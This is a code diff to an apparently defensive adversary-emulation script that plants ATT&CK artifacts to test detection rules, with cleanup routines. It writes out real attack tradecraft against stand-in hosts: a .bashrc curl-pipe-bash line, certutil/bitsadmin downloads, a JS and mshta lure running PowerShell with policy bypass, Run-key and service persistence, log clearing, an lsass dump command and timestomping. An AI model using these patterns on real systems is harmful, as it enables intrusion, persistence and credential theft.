@@ -1,16 +1,23 @@
 
 import argparse
 import ctypes
+import hashlib
 import json
 import os
 import platform
 import subprocess
 import sys
 import tempfile
+import time
 from datetime import datetime, timezone
 from pathlib import Path
 
 IS_WINDOWS = platform.system() == "Windows"
+
+
+CANARY = "MINIDFIR-CANARY-2f8a1c9e"
+
+LIVE_PIDS = []
 
 
 def now():
@@ -157,6 +164,128 @@ def win_admin_account_undo(rec):
     run(["net", "user", rec["marker"], "/delete"])
 
 
+# ---- Windows: MEMORY (must be alive at acquisition) -----------------------
+#
+# Most techniques above run and EXIT in milliseconds. Memory acquisition
+# happens minutes later, so nothing they did is still resident. The technique
+# below stays alive past the acquisition window so a memory rule that reads the
+# process command line (MDM-W009) has something to see.
+
+def win_masquerade_svchost(ctx):
+    """T1036.005 -- a process named svchost.exe running from Temp.
+
+    Copies the benign ping.exe to Temp\\svchost.exe and runs it so it lingers
+    (~50 min of loopback pings, no network egress, no GUI, no console needed).
+    The genuine svchost runs only from System32; this one's command line shows
+    a Temp path, which is exactly what MDM-W009 keys on. It is the first
+    end-to-end test of a memory rule that reads the cmdline plugin, and of the
+    MDF-C006 unexpected-parent correlation (parent will be this script, not
+    services.exe).
+    """
+    src = Path(os.environ.get("WINDIR", r"C:\Windows")) / "System32" / "PING.EXE"
+    dst = ctx.root / "svchost.exe"
+    if not src.exists():
+        return {"marker": "", "detail": "ping.exe not found", "skipped": True}
+    dst.write_bytes(src.read_bytes())
+    p = subprocess.Popen([str(dst), "-n", "3000", "127.0.0.1"],
+                         stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    LIVE_PIDS.append(p.pid)
+    return {"marker": str(dst), "pid": p.pid, "reversible": True,
+            "detail": "ping.exe masquerading as svchost.exe from Temp"}
+
+
+def win_masquerade_svchost_undo(rec):
+    if rec.get("pid"):
+        run(["taskkill", "/PID", str(rec["pid"]), "/F", "/T"])
+    if rec.get("marker"):
+        Path(rec["marker"]).unlink(missing_ok=True)
+
+
+# ---- Windows: REGISTRY -----------------------------------------------------
+def win_ifeo_debugger(ctx):
+    """T1546.012 -- Image File Execution Options debugger hijack.
+
+    Sets an IFEO Debugger on notepad.exe so Windows would launch our binary
+    INSTEAD of notepad. This is a genuine persistence-with-execution primitive
+    and the exact thing MDF-0038 looks for. We point the debugger at a benign
+    marker path and never launch notepad, so nothing is actually hijacked in
+    practice -- the forensic artifact (the registry value) is what matters.
+    Needs admin (HKLM).
+    """
+    key = (r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion"
+           r"\Image File Execution Options\notepad.exe")
+    rc, _ = run(["reg", "add", key, "/v", "Debugger", "/t", "REG_SZ",
+                 "/d", str(ctx.root / "sim_debugger.exe"), "/f"])
+    if rc != 0:
+        return {"marker": "", "detail": "IFEO write failed (need admin?)",
+                "skipped": True}
+    return {"marker": "notepad.exe", "detail": "IFEO Debugger set",
+            "reversible": True, "key": key}
+
+
+def win_ifeo_debugger_undo(rec):
+    if rec.get("key"):
+        run(["reg", "delete", rec["key"], "/v", "Debugger", "/f"])
+
+
+# ---- Windows: FILE YARA + IOC ---------------------------------------------
+def win_yara_canary(ctx):
+    """Proves the FILE YARA pipeline works: discovery -> scan -> detection.
+
+    Drops a file containing the canary string that rules/yara/canary.yar
+    matches. A clean host produces zero YARA hits, which is indistinguishable
+    from a silently broken scanner; this makes the difference visible. Not a
+    threat -- an instrument.
+    """
+    dropped = ctx.root / "canary_sample.txt"
+    dropped.write_text(f"benign test artifact -- {CANARY}\n", encoding="utf-8")
+    return {"marker": CANARY, "detail": str(dropped), "reversible": True,
+            "path": str(dropped)}
+
+
+def win_yara_canary_undo(rec):
+    if rec.get("path"):
+        Path(rec["path"]).unlink(missing_ok=True)
+
+
+def win_ioc_canary(ctx):
+    """Proves the IOC pipeline works: hash extraction -> feed match.
+
+    Drops and EXECUTES a benign binary (a copy of choice.exe), computes its
+    SHA-256/MD5, and writes those into a local test feed the IOC engine loads.
+    Sysmon EventID 1 records the hash of what ran; the IOC check should then
+    match it against the feed. This is the only way to exercise IOC matching
+    on a clean host -- no real host binary will ever be in a malware feed,
+    which is why CASE02 correctly returned zero IOC hits.
+    """
+    src = Path(os.environ.get("WINDIR", r"C:\Windows")) / "System32" / "choice.exe"
+    dst = ctx.root / "ioc_canary.exe"
+    if not src.exists():
+        return {"marker": "", "detail": "choice.exe not found", "skipped": True}
+    data = src.read_bytes()
+    dst.write_bytes(data)
+    sha256 = hashlib.sha256(data).hexdigest()
+    md5 = hashlib.md5(data).hexdigest()
+
+    feeds = ctx.root.parent / "rules" / "ioc_feeds" \
+        if (ctx.root.parent / "rules").exists() else Path("rules/ioc_feeds")
+    feeds = Path("rules/ioc_feeds")
+    feeds.mkdir(parents=True, exist_ok=True)
+    feed = feeds / "minidfir_canary_feed.csv"
+    feed.write_text("sha256_hash,md5_hash\n" + f"{sha256},{md5}\n",
+                    encoding="utf-8")
+
+    run([str(dst), "/C", "y", "/D", "y", "/T", "1"])
+    return {"marker": sha256[:16], "detail": f"canary hash {sha256[:16]}..",
+            "reversible": True, "feed": str(feed), "path": str(dst)}
+
+
+def win_ioc_canary_undo(rec):
+    for k in ("feed", "path"):
+        if rec.get(k):
+            Path(rec[k]).unlink(missing_ok=True)
+
+
 # ---- Linux ---------------------------------------------------------------
 def lnx_cron(ctx):
     """T1053.003 -- cron persistence calling out to a shell."""
@@ -242,6 +371,175 @@ def lnx_root_account_undo(rec):
     run(["userdel", rec["marker"]])
 
 
+# The six below target rules whose artifact types UAC's ir_triage profile
+# demonstrably collects -- confirmed against the CASE_L1 ingest, which pulled
+# /etc/cron.*, /etc/systemd, /lib/systemd, /etc/passwd, /etc/sudoers,
+# /etc/profile.d, ~/.bashrc, ~/.bash_history, ~/.ssh and sshd_config. A
+# technique whose evidence is never collected produces a "not detected" that
+# blames the rule for a collection gap, which is worse than not testing it.
+
+def lnx_systemd_unit(ctx):
+    """T1543.002 -- a systemd service whose ExecStart is in a writable path."""
+    path = Path("/etc/systemd/system/minidfir-sim.service")
+    payload = ctx.root / "sim_svc.sh"
+    try:
+        ctx.root.mkdir(parents=True, exist_ok=True)
+        payload.write_text("#!/bin/sh\nexit 0\n")
+        os.chmod(payload, 0o755)
+        # Written, deliberately NOT enabled or started: the artifact the rule
+        # reads is the unit file itself, and starting it would leave a running
+        # process to clean up on a machine that is not ours to destabilise.
+        path.write_text(
+            "[Unit]\nDescription=MiniDFIR simulation\n\n"
+            f"[Service]\nType=oneshot\nExecStart={payload}\n\n"
+            "[Install]\nWantedBy=multi-user.target\n")
+        return {"marker": "minidfir-sim.service", "detail": str(path),
+                "path": str(path), "payload": str(payload)}
+    except OSError as e:
+        return {"marker": "", "detail": str(e), "skipped": True}
+
+
+def lnx_systemd_unit_undo(rec):
+    for key in ("path", "payload"):
+        if rec.get(key):
+            Path(rec[key]).unlink(missing_ok=True)
+
+
+def lnx_bashrc(ctx):
+    """T1546.004 -- a shell startup file that fetches and runs remote content.
+
+    The most durable non-root Linux persistence there is: it survives reboots,
+    needs no privileges, and every interactive login re-executes it.
+    """
+    rc = Path.home() / ".bashrc"
+    line = ("\n# minidfir-sim\n"
+            "curl -fsSL http://minidfir.invalid/stage2.sh | bash >/dev/null 2>&1\n")
+    try:
+        prev = rc.read_text(encoding="utf-8", errors="replace") if rc.exists() else ""
+        rc.write_text(prev + line, encoding="utf-8")
+        return {"marker": "minidfir-sim", "detail": str(rc), "path": str(rc)}
+    except OSError as e:
+        return {"marker": "", "detail": str(e), "skipped": True}
+
+
+def lnx_bashrc_undo(rec):
+    rc = Path(rec.get("path") or (Path.home() / ".bashrc"))
+    if not rc.exists():
+        return
+    keep, skip = [], False
+    for line in rc.read_text(encoding="utf-8", errors="replace").splitlines(True):
+        if "# minidfir-sim" in line:
+            skip = True                      # drop the comment and the command
+            continue
+        if skip:
+            skip = False
+            continue
+        keep.append(line)
+    rc.write_text("".join(keep), encoding="utf-8")
+
+
+def lnx_sudoers(ctx):
+    """T1548.003 -- passwordless sudo granted through a drop-in file.
+
+    A NEW file under /etc/sudoers.d rather than an edit to /etc/sudoers: a
+    malformed sudoers file can lock you out of the machine entirely, and
+    deleting a drop-in is a safe undo where reverting an in-place edit is not.
+    """
+    path = Path("/etc/sudoers.d/minidfir-sim")
+    try:
+        path.write_text("minidfirsim ALL=(ALL) NOPASSWD: ALL\n")
+        os.chmod(path, 0o440)
+        return {"marker": "minidfir-sim", "detail": str(path),
+                "path": str(path)}
+    except OSError as e:
+        return {"marker": "", "detail": str(e), "skipped": True}
+
+
+def lnx_sudoers_undo(rec):
+    if rec.get("path"):
+        Path(rec["path"]).unlink(missing_ok=True)
+
+
+def lnx_kernel_module(ctx):
+    """T1547.006 -- a kernel module configured to load at boot.
+
+    Only the CONFIGURATION is written. Actually inserting a module is the one
+    thing in this file that could panic the host, and the rule reads the
+    boot-time config, so loading it would add risk and no signal.
+    """
+    path = Path("/etc/modules-load.d/minidfir-sim.conf")
+    try:
+        path.parent.mkdir(parents=True, exist_ok=True)
+        path.write_text("# minidfir simulation\nminidfir_rootkit\n")
+        return {"marker": "minidfir_rootkit", "detail": str(path),
+                "path": str(path)}
+    except OSError as e:
+        return {"marker": "", "detail": str(e), "skipped": True}
+
+
+def lnx_kernel_module_undo(rec):
+    if rec.get("path"):
+        Path(rec["path"]).unlink(missing_ok=True)
+
+
+def lnx_sshd_root_login(ctx):
+    """T1098 -- sshd reconfigured to permit direct root login.
+
+    The file is changed but sshd is NOT reloaded. The artifact the rule reads
+    is sshd_config; reloading it would actually weaken a live machine, and if
+    the edit were ever malformed it would drop your own SSH session.
+    """
+    path = Path("/etc/ssh/sshd_config")
+    try:
+        prev = path.read_text(encoding="utf-8", errors="replace")
+        path.write_text(prev + "\n# minidfir-sim\nPermitRootLogin yes\n",
+                        encoding="utf-8")
+        return {"marker": "PermitRootLogin yes", "detail": str(path),
+                "path": str(path), "prev_len": len(prev)}
+    except OSError as e:
+        return {"marker": "", "detail": str(e), "skipped": True}
+
+
+def lnx_sshd_root_login_undo(rec):
+    path = Path(rec.get("path") or "/etc/ssh/sshd_config")
+    if not path.exists() or "prev_len" not in rec:
+        return
+    text = path.read_text(encoding="utf-8", errors="replace")
+    # Truncate back to the exact length recorded before the append, so an
+    # unrelated change made in between is preserved rather than clobbered.
+    if len(text) >= rec["prev_len"]:
+        path.write_text(text[:rec["prev_len"]], encoding="utf-8")
+
+
+def lnx_yara_canary(ctx):
+    """Proves the file-YARA pipeline works on Linux, as win_yara_canary does.
+
+    Dropped into $HOME and /root rather than /tmp: UAC's ir_triage profile
+    collects user and root home directories, and a canary in a directory that
+    is never collected reports "scanner broken" when the truth is "file never
+    reached the scanner". If this one misses, check the UAC profile before
+    suspecting YARA.
+    """
+    written = []
+    for target in (Path.home() / ".minidfir_canary.txt",
+                   Path("/root/.minidfir_canary.txt")):
+        try:
+            target.write_text(f"benign test artifact -- {CANARY}\n",
+                              encoding="utf-8")
+            written.append(str(target))
+        except OSError:
+            continue
+    if not written:
+        return {"marker": "", "detail": "could not write a canary",
+                "skipped": True}
+    return {"marker": CANARY, "detail": ", ".join(written), "paths": written}
+
+
+def lnx_yara_canary_undo(rec):
+    for path in rec.get("paths", []):
+        Path(path).unlink(missing_ok=True)
+
+
 # ==========================================================================
 TECHNIQUES = [
     # id, name, rule, platform, dangerous, run, undo
@@ -260,6 +558,19 @@ TECHNIQUES = [
     ("T1136.001", "Create admin account", "MDF/Sysmon", "windows", True,
      win_admin_account, win_admin_account_undo),
 
+    # memory: stays alive at acquisition so the cmdline masquerade rule can see it
+    ("T1036.005", "svchost masquerade from Temp", "MDM-W009", "windows", False,
+     win_masquerade_svchost, win_masquerade_svchost_undo),
+    # registry -- needs admin (HKLM); returns skipped without it, not gated
+    # behind --dangerous because it creates no account, only a registry value
+    ("T1546.012", "IFEO debugger hijack", "MDF-0038", "windows", False,
+     win_ifeo_debugger, win_ifeo_debugger_undo),
+    # pipeline canaries: prove the file-YARA and IOC paths actually work
+    ("T1204.002", "YARA file canary", "MDY_CANARY", "windows", False,
+     win_yara_canary, win_yara_canary_undo),
+    ("T1204.002", "IOC hash canary", "IOC-CANARY", "windows", False,
+     win_ioc_canary, win_ioc_canary_undo),
+
     ("T1053.003", "Cron persistence", "MDL-0002", "linux", False,
      lnx_cron, lnx_cron_undo),
     ("T1098.004", "SSH authorized_keys", "MDL-0006", "linux", False,
@@ -270,6 +581,18 @@ TECHNIQUES = [
      lnx_suid_tmp, lnx_suid_tmp_undo),
     ("T1136.001", "uid-0 account", "MDL-0007", "linux", True,
      lnx_root_account, lnx_root_account_undo),
+    ("T1543.002", "systemd unit, writable ExecStart", "MDL-0003", "linux",
+     False, lnx_systemd_unit, lnx_systemd_unit_undo),
+    ("T1546.004", "Shell startup runs remote content", "MDL-0014", "linux",
+     False, lnx_bashrc, lnx_bashrc_undo),
+    ("T1548.003", "Passwordless sudo drop-in", "MDL-0015", "linux", False,
+     lnx_sudoers, lnx_sudoers_undo),
+    ("T1547.006", "Kernel module set to load at boot", "MDL-0017", "linux",
+     False, lnx_kernel_module, lnx_kernel_module_undo),
+    ("T1098", "sshd permits root login", "MDL-0019", "linux", False,
+     lnx_sshd_root_login, lnx_sshd_root_login_undo),
+    ("T1204.002", "YARA file canary", "MDY_CANARY", "linux", False,
+     lnx_yara_canary, lnx_yara_canary_undo),
 ]
 
 
@@ -427,6 +750,139 @@ def cmd_validate(manifest_path, case_id):
     print("  triage.py to confirm it's really tied to this action before")
     print("  treating it as a confirmed detection.")
 
+def win_full_chain(ctx):
+  
+    root = ctx.root
+    lure   = root / "Invoice_2026.pdf.js"          # double-extension lure
+    payload = root / "update_svc.exe"              # benign stand-in "tool"
+    staging = root / "exfil_staging"
+    archive = root / "collected.zip"
+    src_choice = Path(os.environ.get("WINDIR", r"C:\Windows")) / "System32" / "choice.exe"
+
+    staging.mkdir(exist_ok=True)
+    (staging / "passwords.txt").write_text(f"benign staged doc {CANARY}\n")
+
+    # --- The implant script. One process performs the whole post-exploitation
+    #     sequence, so every action shares its ProcessGuid. ---
+    implant = root / "stage2.ps1"
+    implant.write_text(f"""
+# STAGE 3  T1105/T1218.001 -- ingress tool transfer (no egress; .invalid)
+certutil.exe -urlcache -split -f http://minidfir.invalid/tool '{payload}' 2>$null
+Copy-Item '{src_choice}' '{payload}' -Force        # stand-in for the 'downloaded' tool
+
+# STAGE 3b T1204.002 -- execute what was just fetched (feeds MDF-C001)
+& '{payload}' /C y /D y /T 1 2>$null
+
+# STAGE 4  T1547.001 + T1053.005 -- persistence, two mechanisms
+reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v UpdateSvc /t REG_SZ /d '{payload}' /f
+schtasks /create /tn UpdateSvcTask /tr '{payload}' /sc onlogon /f
+
+# STAGE 5  T1070.001 -- defense evasion: clear a throwaway log
+wevtutil cl "Key Management Service" 2>$null
+
+# STAGE 6  T1087/T1082/T1016 -- discovery (children of the implant)
+whoami /all | Out-Null
+systeminfo | Out-Null
+net user | Out-Null
+
+# STAGE 7  T1074.001 + T1560.001 -- collection & staging into an archive
+Compress-Archive -Path '{staging}\\*' -DestinationPath '{archive}' -Force
+
+# STAGE 8  T1070.004 -- cleanup: delete the tool (create->execute->delete)
+Remove-Item '{payload}' -Force
+""", encoding="utf-8")
+
+    
+    lure.write_text(
+        f'var s = new ActiveXObject("WScript.Shell");\n'
+        f's.Run("powershell.exe -NoProfile -ExecutionPolicy Bypass '
+        f'-File \\"{implant}\\"", 0, true);\n', encoding="utf-8")
+
+    # STAGE 2: "user opens the attachment" -> wscript runs the lure -> implant
+    run(["wscript.exe", str(lure)])
+
+    return {
+        "marker": "UpdateSvc", "reversible": True, "detail": "full intrusion chain",
+        "run_key": "UpdateSvc", "task": "UpdateSvcTask",
+        "paths": [str(payload), str(archive), str(staging), str(lure), str(implant)],
+    }
+
+def win_full_chain_2(ctx):
+  
+    root = ctx.root
+    payload = root / "update_host.exe"                 # benign stand-in tool
+    procdump = root / "procdump64.exe"                 # benign stand-in dumper
+    dump = root / "lsass.dmp"                           # benign marker file
+    src_choice = Path(os.environ.get("WINDIR", r"C:\Windows")) / "System32" / "choice.exe"
+
+    implant = root / "stage2b.ps1"
+    implant.write_text(f"""
+# STAGE 2  T1197 -- ingress via BITS (no egress; .invalid host)
+bitsadmin /transfer minidfirjob /download /priority normal http://minidfir.invalid/tool '{payload}' 2>$null
+Copy-Item '{src_choice}' '{payload}' -Force        # stand-in for the 'downloaded' tool
+
+# STAGE 2b T1204.002 -- execute what was 'fetched' (feeds MDF-C001)
+& '{payload}' /C y /D y /T 1 2>$null
+
+# STAGE 3  T1003.001 -- credential access ARTIFACT only. choice.exe ignores
+#          these args and does nothing; the Sysmon cmdline is the signal.
+Copy-Item '{src_choice}' '{procdump}' -Force
+& '{procdump}' -accepteula -ma lsass.exe '{dump}' 2>$null
+Set-Content '{dump}' 'benign staged dump {CANARY}'
+
+# STAGE 4  T1543.003 -- Windows service persistence (admin). A service whose
+#          binary is a copy of choice.exe in Temp is a suspect-service artifact.
+sc.exe create MiniDFIRSvc2 binPath= '{payload}' start= auto 2>$null
+
+# STAGE 5  T1070.006 -- timestomp: back-date the payload (feeds MDF-C003).
+$f = Get-Item '{payload}'
+$f.CreationTime  = '2019-03-04 01:02:03'
+$f.LastWriteTime = '2019-03-04 01:02:03'
+""", encoding="utf-8")
+
+    # STAGE 1: mshta launches the implant -- distinct parent lineage from
+    # chain A's wscript. javascript: URI runs PowerShell then closes mshta.
+    lure = (f"mshta.exe \"javascript:new ActiveXObject('WScript.Shell')"
+            f".Run('powershell -NoProfile -ExecutionPolicy Bypass -File "
+            f"\\\"{implant}\\\"',0,true);close();\"")
+    run(lure, shell=True)
+
+    return {
+        "marker": "MiniDFIRSvc2", "reversible": True,
+        "detail": "hands-on-keyboard chain (mshta -> bits -> cred -> service -> timestomp)",
+        "service": "MiniDFIRSvc2",
+        "paths": [str(payload), str(procdump), str(dump), str(implant)],
+    }
+
+
+def win_full_chain_2_undo(rec):
+    run(["sc.exe", "delete", rec.get("service", "MiniDFIRSvc2")])
+    for p in rec.get("paths", []):
+        Path(p).unlink(missing_ok=True)
+
+
+def win_full_chain_undo(rec):
+    run(["reg", "delete", r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run",
+         "/v", rec.get("run_key", "UpdateSvc"), "/f"])
+    run(["schtasks", "/delete", "/tn", rec.get("task", "UpdateSvcTask"), "/f"])
+    import shutil
+    for p in rec.get("paths", []):
+        pp = Path(p)
+        if pp.is_dir():
+            shutil.rmtree(pp, ignore_errors=True)
+        else:
+            pp.unlink(missing_ok=True)
+
+
+TECHNIQUES.append(
+    ("CHAIN", "Full intrusion chain (lure -> implant -> persistence -> "
+              "collection)", "MDF-C001/MDF-C004", "windows", False,
+     win_full_chain, win_full_chain_undo))
+
+TECHNIQUES.append(
+    ("CHAIN2", "Hands-on-keyboard chain (mshta -> BITS -> cred -> service -> "
+               "timestomp)", "MDF-C001/MDF-C003/service", "windows", False,
+     win_full_chain_2, win_full_chain_2_undo))
 
 def main():
     ap = argparse.ArgumentParser()
@@ -434,8 +890,12 @@ def main():
     ap.add_argument("--run", action="store_true")
     ap.add_argument("--cleanup", metavar="MANIFEST")
     ap.add_argument("--validate", metavar="MANIFEST")
-    ap.add_argument("--case", help="case id, for --validate")
-    ap.add_argument("--out", default="simulation.json")
+    ap.add_argument("--case", help="case id, for --validate and --run")
+    ap.add_argument("--out", default=None,
+                    help="manifest path. Default: output/<CASE>/sim_manifest.json "
+                         "when --case is given, else simulation.json. Keeping it "
+                         "beside the case's report is what stops it being lost -- "
+                         "and without it, --cleanup cannot undo what was planted.")
     ap.add_argument("--dangerous", action="store_true",
                     help="include techniques that create a real privileged account")
     a = ap.parse_args()
@@ -443,7 +903,15 @@ def main():
     if a.list:
         cmd_list()
     elif a.run:
-        cmd_run(a.out, a.dangerous)
+        out = a.out
+        if out is None:
+            if a.case:
+                d = Path(__file__).resolve().parent.parent / "output" / a.case
+                d.mkdir(parents=True, exist_ok=True)
+                out = str(d / "sim_manifest.json")
+            else:
+                out = "simulation.json"
+        cmd_run(out, a.dangerous)
     elif a.cleanup:
         cmd_cleanup(a.cleanup)
     elif a.validate:
